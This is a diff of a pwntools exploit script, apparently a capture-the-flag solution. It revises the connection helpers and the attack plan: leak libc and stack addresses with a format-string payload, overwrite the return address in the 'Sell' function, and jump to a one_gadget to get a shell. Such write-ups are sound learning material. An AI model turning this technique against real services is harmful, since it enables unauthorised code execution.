@@ -13,13 +13,13 @@ cmd = '''
     continue
 '''
 
-_option = {'run' : process(_path), 
-           'exp' : remote(add, port)}
+_option = {'run' : lambda: process(_path), 
+           'exp' : lambda: remote(add, port)}
 
 def conn():
     if(len(sys.argv) == 1):
         return gdb.debug(_path, cmd)
-    return _option[sys.argv[1]]
+    return _option[sys.argv[1]]()
 
 def p(_data):
     return p64(_data, endian = 'little')
@@ -51,10 +51,8 @@ _arg = []
 context.log_level = 'debug'
 
 def main():
-    #There are 2 format string bug in 2 functions:
-    #- Sell will allow us to use format string manytime we want.
-    #- Exit and leave infomations back would allow us format string 1 time then leave ret.
-    #My idea is use format string in Sell to setup rop chain so that exit leave ret would jmp into one_gadget and get the shell.
+    #There is a format string bug in Sell, and we can use it as many times as we want.
+    #My idea is use format string in Sell to overwrite the return address, so that leaving Sell would jmp into one_gadget and get the shell.
 
     #Leaking libc and stack so that one gadget could work correctly.
     _format = b'|%25$p||%15$p|'
